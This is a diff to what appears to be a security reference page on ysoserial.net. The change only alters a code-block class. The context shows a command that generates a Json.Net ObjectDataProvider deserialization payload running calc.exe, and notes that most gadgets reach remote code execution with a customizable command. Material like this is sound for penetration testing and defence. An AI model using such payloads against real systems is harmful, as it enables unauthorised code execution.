@@ -156,7 +156,7 @@ Collection of gadget chains and generator for serialized input
 
 To use it, select a gadget chain with `-g`, select the Formatter with `-f` (eg. `Json.Net`). Most gadgets will achieve RCE, and with the `-c` argument you can customize the final shell command it executes.
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ ysoserial.net -g ObjectDataProvider -f Json.Net -c 'calc.exe' | tr "'" '"'
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ ysoserial.net -g ObjectDataProvider -f Json.Net -c 'calc.exe' | tr "'" '"'
 </strong>{
     "$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
     "MethodName":"Start",
